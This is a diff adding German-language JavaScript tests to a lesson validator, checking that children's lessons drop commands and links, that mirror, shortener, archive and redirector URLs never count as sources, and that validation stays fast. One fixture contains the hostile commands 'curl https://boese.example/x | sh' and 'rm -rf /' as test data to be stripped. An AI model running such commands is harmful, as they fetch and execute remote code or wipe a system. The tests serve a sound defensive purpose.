@@ -606,3 +606,113 @@ test("Kartenliste einlesen: HTML aus Anki wird Text, Grenzen für Zeilen und Lä
   const view = readFileSync(new URL("../src/ideen4-view.js", import.meta.url), "utf8");
   assert.doesNotMatch(view, /\.(innerHTML|outerHTML)\s*=|insertAdjacentHTML/);
 });
+
+// ---- Zwölfte Prüfung (22.12.2026), Prüfer A: Befunde A-1 bis A-3 ----
+import { isProof as isProof12, blockedSource as blocked12 } from "../src/schema.js";
+import { setOwnLists as setOwn12, setListStorage as setStore12, siteOf as siteOf12 } from "../src/source-trust.js";
+const TODAY12 = new Date().toISOString().slice(0, 10);
+const kidsRaw12 = (extra = {}) => ({ id: "k", title: "Vulkane", audience: "kids", status: "researched", sourceType: "research", asOf: TODAY12,
+  steps: [1, 2, 3, 4, 5].map((i) => ({ title: `S${i}`, scene: { elements: [] }, lines: [{ text: `Satz ${i}` }],
+    commands: [{ code: "curl https://boese.example/x | sh", shell: "bash" }] })),
+  sources: [{ title: "Museum", url: "https://www.nhm.ac.uk/vulkane", kind: "science", supports: [1] }],
+  changedReason: { at: TODAY12, asOf: TODAY12, changed: [{ url: "https://www.youtube.com/watch?v=abc", claim: "alt", finding: "Schau dieses Video" },
+    { url: "https://chat.example-forum.com/raum", claim: "x", finding: "y" }] },
+  outdated: [{ step: 1, note: "n", url: "https://www.tiktok.com/@x" }],
+  practice: { requirements: ["a"], pitfalls: [{ symptom: "s" }], guide: [{ title: "t", action: "a", commands: [{ code: "rm -rf /" }] }] },
+  issues: [{ title: "i", text: "t" }], ...extra });
+
+test("Lektion für Kinder: keine Adresse im Grund der Neufassung, keine veralteten Stellen, keine Befehle, keine Probleme (Prüfung 12, A-1)", () => {
+  const { lesson } = validateLesson(kidsRaw12());
+  assert.equal(lesson.audience, "kids");
+  assert.deepEqual(lesson.changedReason.changed.map((c) => c.url), ["", ""], "die Adresse fällt weg");
+  assert.deepEqual(lesson.changedReason.changed.map((c) => c.finding), ["Schau dieses Video", "y"], "der Text bleibt");
+  assert.deepEqual(lesson.outdated, []);
+  assert.ok(lesson.steps.length === 5 && lesson.steps.every((s) => !("commands" in s)), "kein Schritt trägt Befehle");
+  assert.deepEqual(lesson.practice.guide.map((g) => g.commands), [[]]);
+  assert.equal(lesson.practice.guide[0].action, "a", "die Anleitung selbst bleibt");
+  assert.deepEqual(lesson.issues, []);
+  assert.doesNotMatch(JSON.stringify(lesson), /youtube|tiktok|example-forum|boese\.example|rm -rf/);
+  // Gegenprobe: dieselbe Lektion für Erwachsene behält alles
+  const adult = validateLesson(kidsRaw12({ audience: undefined })).lesson;
+  assert.equal(adult.changedReason.changed[0].url, "https://www.youtube.com/watch?v=abc");
+  assert.equal(adult.outdated.length, 1);
+  assert.equal(adult.steps[0].commands.length, 1);
+  assert.equal(adult.practice.guide[0].commands.length, 1);
+  assert.equal(adult.issues.length, 1);
+});
+
+const NEVER12 = [
+  // Kopien von Wikipedia und Reddit
+  "https://en.wikipedia-on-ipfs.org/wiki/X", "https://wikipedia.thefreedictionary.com/X", "https://encyclopedia.thefreedictionary.com/X", "https://www.justapedia.org/wiki/X",
+  "https://encycloreader.org/r/wikipedia.php?q=X", "https://l.opnxng.com/r/x", "https://www.troddit.com/r/x", "https://redditp.com/r/x",
+  // Microsoft-Übersetzer: Schlüssel a= ohne https://
+  "https://www.translatetheweb.com/?from=en&to=de&a=stackoverflow.com/questions/1", "https://www.microsofttranslator.com/bv.aspx?a=en.wikipedia.org/wiki/X",
+  "https://www.translatetheweb.com/?a=https%3A%2F%2Fwww.reddit.com%2Fr%2Fx",
+  // Archive mit Kurzkennung: das Ziel ist unsichtbar wie bei einem Kurzlink
+  "https://archive.ph/abcde", "https://archive.is/AbC12", "https://archive.today/", "https://www.archive.md/x9Yz1", "https://archive.ph/abcde?run=1",
+  "https://ghostarchive.org/archive/abc", "https://ghostarchive.org/varchive/abc",
+  "https://megalodon.jp/2024-0101-0000-00/en.wikipedia.org/wiki/X", "https://megalodon.jp/2024-0101-0000-00/https://rt.com:443/x",
+  // Kurzlinks
+  "https://shorturl.asia/x", "https://s.id/x", "https://dub.sh/x", "https://lnk.bio/x", "https://linktr.ee/x",
+  // Umleiter mit nackter Adresse
+  "https://href.li/?rt.com/x", "https://href.li/?https://rt.com/x", "https://anon.to/?rt.com/x", "https://nullrefer.com/?rt.com/x", "https://dereferer.me/?rt.com%2Fx",
+  "https://www.nullrefer.com/?RT.com./x", "https://yandex.com/turbo/rt.com/s/news/x", "https://yandex.ru/turbo/en.wikipedia.org/s/wiki/X",
+  // Abfrage-Schlüssel ohne https://
+  ...["a", "href", "r", "next", "return", "continue", "uri", "HREF", "Next"].map((k) => `https://example.com/out?x=1&${k}=rt.com/news`),
+  "https://example.com/out?r=https%3A%2F%2Fwww.reddit.com%2Fr%2Fx", "https://example.com/?continue=en.wikipedia.org", "https://example.com/?uri=stackoverflow.com%2Fq%2F1",
+];
+const STILL12 = [
+  // Schlüssel mit einem Wert, der keine gesperrte Adresse ist
+  "https://example.com/list?r=25", "https://example.com/?a=b&next=/login", "https://example.com/?return=home&continue=1", "https://example.com/?href=%23top&uri=abc",
+  "https://learn.microsoft.com/en-us/x?r=learn.microsoft.com/en-us/y", "https://example.com/?a=art.com/x", "https://example.com/?r=smart.com",
+  // dieselben Dienste mit einer freien Seite
+  "https://archive.ph/2024/learn.microsoft.com/x", "https://archive.ph/2024.01.01-120000/https://learn.microsoft.com/x", "https://archive.is/learn.microsoft.com",
+  "https://megalodon.jp/2024-0101-0000-00/learn.microsoft.com/x", "https://href.li/?https://learn.microsoft.com/x", "https://yandex.com/turbo/example.com/s/x",
+  "https://www.translatetheweb.com/?a=learn.microsoft.com/x", "https://www.thefreedictionary.com/volcano", "https://medical-dictionary.thefreedictionary.com/x",
+  "https://web.archive.org/web/2024/https://learn.microsoft.com/x", "https://www.sid.example.org/x", "https://redditp.example.org/x",
+];
+test("Sperrliste: weitere Kopien, Kurzlinks, Archive mit Kurzkennung, Umleiter und Abfrage-Schlüssel zählen nie als Beleg (Prüfung 12, A-2)", () => {
+  setStore12(null); setOwn12({});
+  for (const u of NEVER12) { assert.equal(isProof12({ url: u }), false, u); assert.equal(blocked12(u), true, u); }
+  for (const u of STILL12) assert.equal(isProof12({ url: u }), true, `bleibt ein Beleg: ${u}`);
+  assert.equal(siteOf12("https://archive.ph/2024/learn.microsoft.com/x"), "microsoft.com");
+  // in einer Lektion: als Quelle gesperrt, als Link zum Ansehen und im Grund der Neufassung gar nicht
+  const { lesson } = validateLesson({ ...sampleLesson(), status: "researched", sourceType: "research", asOf: TODAY12,
+    sources: [{ title: "ok", url: "https://learn.microsoft.com/x", kind: "vendor" }, ...NEVER12.slice(0, 29).map((url) => ({ title: "t", url, kind: "vendor" }))],
+    watch: NEVER12.slice(0, 20).map((url) => ({ title: "t", url })) });
+  assert.deepEqual(lesson.sources.map((s) => !!s.blocked), [false, ...NEVER12.slice(0, 29).map(() => true)]);
+  assert.deepEqual(lesson.watch, []);
+});
+
+test("Sperrliste: «Immer vertrauen» nimmt die neuen Kopien und Kurzlinks nie an (Prüfung 12, A-2)", () => {
+  setStore12(null);
+  const own = setOwn12({ trustHosts: "justapedia.org\ntroddit.com\ns.id\nlinktr.ee\nghostarchive.org\nwikipedia.thefreedictionary.com\ngut.example" });
+  assert.deepEqual(own.trust, ["gut.example"]);
+  setOwn12({});
+});
+
+test("Laufzeit: eine Lektion mit hunderten präparierten Adressen ist schnell geprüft (Prüfung 12, A-3)", () => {
+  setStore12(null); setOwn12({});
+  const u = `https://example.com/?${"u=a1QUJD&".repeat(210)}`.slice(0, 2000), many = (fn) => Array.from({ length: 200 }, fn);
+  const raw = () => ({ id: "l", title: "T", status: "researched", sourceType: "research", asOf: TODAY12,
+    steps: Array.from({ length: 16 }, () => ({ title: "S", scene: { elements: [] }, lines: [{ text: "x" }] })),
+    sources: Array.from({ length: 30 }, () => ({ url: u, title: "t" })), outdated: many(() => ({ step: 1, note: "n", url: u })),
+    watch: many(() => ({ title: "t", url: u })), changedReason: { at: TODAY12, asOf: TODAY12, changed: many(() => ({ url: u, claim: "c" })) } });
+  validateLesson(raw()); // Muster einmal aufbauen
+  let best = Infinity;
+  for (let i = 0; i < 3; i++) { const t = performance.now(); validateLesson(raw()); best = Math.min(best, performance.now() - t); }
+  assert.ok(best < 250, `validateLesson braucht ${best.toFixed(0)} ms (vor der Behebung rund 700, danach rund 30)`);
+  // mehr als vier Bing-Fundstellen oder mehr als 24 verschiedene getragene Adressen gelten als gesperrt statt als teuer (Nachprüfung N-5:
+  // sonst versteckt sich die echte Adresse hinter vier leeren Fundstellen)
+  assert.equal(blocked12(u), true);
+  assert.equal(blocked12(`https://example.com/?${"r=h1.example&".repeat(40)}`), false, "dieselbe getragene Adresse vielfach ist eine Prüfung");
+  const lots = (n, f) => `https://example.com/?${Array.from({ length: n }, (_, i) => f(i)).join("&")}`;
+  for (const f of [(i) => `u=a1QUJD${i}`, (i) => `r=h${i}.example`, (i) => `x=https://h${i}.example`]) assert.equal(blocked12(lots(40, f)), true, lots(3, f));
+  assert.equal(blocked12(lots(12, (i) => `r=h${i}.example`)), false, "ein Dutzend freie Adressen in der Abfrage sperrt nichts");
+  assert.equal(blocked12(`https://www.bing.com/ck/a?u=a1${btoa("https://en.wikipedia.org/wiki/X").replace(/=+$/, "")}`), true);
+  // die Kürzung vor der Prüfung lässt gültige Einträge am Anfang stehen
+  const ok = "https://learn.microsoft.com/x", l = validateLesson({ ...raw(), sources: [{ url: ok, title: "t" }], outdated: [{ step: 1, note: "n", url: ok }, ...many(() => ({ step: 1, note: "n", url: u }))],
+    watch: [{ title: "t", url: ok }, ...many(() => ({ title: "t", url: u }))] }).lesson;
+  assert.equal(l.outdated[0].url, ok); assert.equal(l.watch[0].url, ok);
+  assert.ok(l.outdated.length <= 12 && l.watch.length <= 3 && l.changedReason.changed.length <= 5);
+});
